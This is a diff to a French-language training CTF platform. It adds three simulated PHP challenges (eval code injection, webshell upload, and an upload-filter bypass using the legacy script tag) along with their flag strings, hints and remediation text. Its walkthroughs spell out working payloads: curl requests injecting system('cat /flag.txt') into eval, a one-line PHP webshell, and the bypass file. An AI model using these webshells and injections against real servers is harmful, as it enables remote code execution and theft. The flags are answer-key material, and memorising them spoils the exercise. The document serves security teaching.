@@ -75,6 +75,10 @@ FLAGS = {
     "p_lfi_hard": "d0ubl3_dot_sl4sh_byp4ss3s_s1ngl3_p4ss_f1lt3r",
     "p_ssrf_easy": "ssrf_f4c1l3_l0c4lh0st_4dm1n_p4n3l",
     "p_ssrf_hard": "bl4ckl1st_f0rg0t_th3_l3g4cy_4l14s",
+    # --- Scribes de Verre : PHP simulé (injection de code + webshell) ---
+    "p_php_eval": "3v4l_php_3st_un3_p0rt3_0uv3rt3_sur_l3_sh3ll",
+    "p_php_upload": "un_p0int_php_t3l3v3rs3_3st_un_w3bsh3ll",
+    "p_php_filter": "l4_b4l1s3_h3r1t33_sc1pt_php_c0nt0urn3_l3_f1ltr3",
 }
 
 
@@ -1715,6 +1719,136 @@ Merkle-Damgård (MD5, SHA-1, SHA-256, SHA-512) : c'est systématiquement vulnér
 longueur. Toujours utiliser **HMAC** (`HMAC-SHA256`, etc.), dont la double application du hash
 neutralise précisément cette attaque — ou un hash "sponge" (SHA-3/BLAKE2/BLAKE3), non sujet à ce
 problème même en mode `H(secret||message)`.""",
+    },
+    {
+        "key": "p_php_eval",
+        "name": "Le Parchemin Exécutable — Injection de Code PHP (eval)",
+        "category": "4 — Le Camp des Orcs (Injection)",
+        "value": 175,
+        "difficulty": "Normal",
+        "base_url": "http://127.0.0.1:5022",
+        "description": """Une « calculatrice de runes » en PHP évalue ton expression avec
+`eval("return " . $_GET['expr'] . ";")`. Or **tout ce qui entre dans `eval()` est du code PHP** —
+pas seulement de l'arithmétique. Une fonction système PHP (`system`, `shell_exec`, `passthru`,
+backticks) exécute alors une commande.
+
+> Adaptation CHRONOS : le PHP est **simulé** (aucun interpréteur PHP, aucun `subprocess`, aucun
+> `eval`/`exec` Python sur ton entrée) — rien ne s'exécute sur ta machine. Seul le comportement
+> observable est fidèle.
+
+*(Théorie de l'injection de code : voir la page* **Les Cours** *, section 4.)*
+
+**1. Confirmer que c'est bien `eval` et pas une simple calculatrice :**
+```
+?expr=7*6        → 42
+?expr=phpinfo()  → la version PHP s'affiche
+```
+
+**2. Exécuter une commande** (plusieurs écritures équivalentes) :
+```bash
+curl -s "http://127.0.0.1:5022/?expr=system('cat /flag.txt')"
+curl -s "http://127.0.0.1:5022/?expr=shell_exec('cat flag.txt')"
+curl -s "http://127.0.0.1:5022/?expr=`cat /flag.txt`"
+```
+`ls` liste les fichiers, `cat flag.txt` révèle le sceau.""",
+        "hint": "La page évalue du code PHP, pas de l'arithmétique. Mets-y un appel système : `?expr=system('cat /flag.txt')`.",
+        "defense": """### Comment le sceau se brise
+```bash
+curl -s "http://127.0.0.1:5022/?expr=system('cat /flag.txt')"
+```
+
+### La correction
+Ne JAMAIS passer d'entrée utilisateur à `eval()`. Pour évaluer une expression arithmétique, un
+parseur dédié (liste blanche de tokens `0-9 + - * / ( )`) suffit — jamais `eval`. En PHP, aucune
+fonction `eval`/`assert`/`create_function` ne doit toucher une valeur contrôlée par l'utilisateur,
+et `disable_functions` doit couper `system`, `shell_exec`, `passthru`, `exec`, `popen`, `proc_open`.""",
+    },
+    {
+        "key": "p_php_upload",
+        "name": "Le Grimoire Téléversé — Upload de Webshell PHP",
+        "category": "5 — L'Archive des Humains (Fichiers)",
+        "value": 150,
+        "difficulty": "Facile",
+        "base_url": "http://127.0.0.1:5023",
+        "description": """Le dépôt de parchemins accepte **n'importe quel fichier** et le sert ensuite
+depuis `/uploads/<nom>`. Pire : il **exécute** les fichiers `.php`. Téléverse un *webshell* — une
+petite page PHP qui exécute la commande que tu lui passes — puis appelle-le.
+
+> Adaptation CHRONOS : PHP **simulé**, fichiers téléversés gardés **en mémoire** (jamais écrits
+> sur ton disque), aucune exécution réelle.
+
+*(Théorie : upload non restreint → RCE. Voir* **Les Cours** *, section 5.)*
+
+**1. Écrire le webshell** `shell.php` :
+```php
+<?php system($_GET['c']); ?>
+```
+
+**2. Le téléverser puis l'appeler** :
+```bash
+curl -s -F "f=@shell.php" http://127.0.0.1:5023/
+curl -s "http://127.0.0.1:5023/uploads/shell.php?c=cat%20/flag.txt"
+```
+Sans outil : utilise le formulaire de la page, puis ouvre
+`http://127.0.0.1:5023/uploads/shell.php?c=cat /flag.txt`.""",
+        "hint": "Un fichier `.php` déposé est exécuté par le serveur. Téléverse `<?php system($_GET['c']); ?>` dans `shell.php`, puis ouvre `/uploads/shell.php?c=cat /flag.txt`.",
+        "defense": """### Comment le sceau se brise
+```bash
+printf '<?php system($_GET["c"]); ?>' > shell.php
+curl -s -F "f=@shell.php" http://127.0.0.1:5023/
+curl -s "http://127.0.0.1:5023/uploads/shell.php?c=cat /flag.txt"
+```
+
+### La correction
+Valider le type par le contenu (pas l'extension), stocker les fichiers HORS de la racine web,
+les servir avec un `Content-Type` fixe et **jamais** interprétés (pas de handler PHP sur le
+dossier d'upload), renommer avec un identifiant aléatoire et une extension en liste blanche
+(`.png`, `.pdf`...). Un `.php` téléversé ne doit jamais pouvoir être exécuté.""",
+    },
+    {
+        "key": "p_php_filter",
+        "name": "Le Sceau du Scribe — Upload Filtré (Balise PHP Héritée)",
+        "category": "5 — L'Archive des Humains (Fichiers)",
+        "value": 300,
+        "difficulty": "Difficile",
+        "base_url": "http://127.0.0.1:5024",
+        "description": """Même dépôt que « Le Grimoire Téléversé », mais **durci** : un filtre refuse
+tout fichier contenant la séquence `<?` (donc `<?php` **et** `<?=`). Le webshell classique est
+bloqué. Pourtant le moteur PHP connaît une **autre** ouverture de code, sans `<?`.
+
+> Adaptation CHRONOS : PHP **simulé**. Le moteur reconnaît les deux syntaxes d'ouverture ; le
+> filtre, lui, n'en connaît qu'une.
+
+*(Voir* **Les Cours** *, section 5 — sous-type « contournement de filtre d'upload ».)*
+
+**1. La balise héritée.** PHP 5 acceptait `<script language="php"> ... </script>` comme bloc de
+code. Elle a été **supprimée en PHP 7.0** (RFC *Remove alternative PHP tags*) — mais ce filtre
+n'a jamais été mis à jour, et il ne cherche que `<?`.
+
+**2. Le parchemin de contournement** `bypass.php` :
+```php
+<script language="php">system('cat /flag.txt');</script>
+```
+
+**3. Téléverser puis appeler** :
+```bash
+curl -s -F "f=@bypass.php" http://127.0.0.1:5024/
+curl -s "http://127.0.0.1:5024/uploads/bypass.php"
+```
+(Pas de `<?` dans le fichier → le filtre laisse passer ; le moteur exécute quand même.)""",
+        "hint": "Le filtre ne bloque que `<?`. La balise héritée `<script language=\"php\">system('cat /flag.txt');</script>` ouvre du code PHP sans `<?` — téléverse-la dans un `.php`.",
+        "defense": """### Comment le sceau se brise
+```bash
+printf '<script language="php">system("cat /flag.txt");</script>' > bypass.php
+curl -s -F "f=@bypass.php" http://127.0.0.1:5024/
+curl -s "http://127.0.0.1:5024/uploads/bypass.php"
+```
+
+### La correction
+Une liste noire de motifs est toujours contournable (balises héritées, casse, encodage, doubles
+extensions `.php.jpg`, `.phtml`/`.php5`...). La vraie défense est une **liste blanche** : stocker
+hors racine web, servir avec un `Content-Type` fixe non exécuté, renommer avec une extension
+autorisée. Ne jamais faire reposer la sécurité d'un upload sur la détection d'une chaîne interdite.""",
     },
 ]
 
